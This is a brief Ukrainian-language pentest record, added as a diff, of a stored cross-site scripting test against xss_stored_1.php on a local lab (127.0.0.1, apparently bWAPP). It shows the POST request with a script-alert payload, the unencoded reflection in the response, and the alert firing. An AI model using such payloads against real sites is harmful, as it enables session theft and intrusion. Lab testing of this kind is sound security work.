@@ -1,0 +1,8 @@
+# V6 — Stored XSS (блог) — xss_stored_1.php
+Cookie: security_level=1; PHPSESSID=<сесія bee>
+Запит: POST /xss_stored_1.php
+Тіло: {"entry": "<script>alert(document.domain)</script>", "blog": "submit", "entry_add": ""}
+HTTP 200
+Фрагмент відповіді: <td>bee</td> <td>2026-12-11 15:16:19</td> <td><script>alert(document.domain)</script></td> </tr> <tr height="40"> <td align="center">2
+Payload у відповіді без кодування: ТАК
+alert() у браузері: ТАК — 127.0.0.1
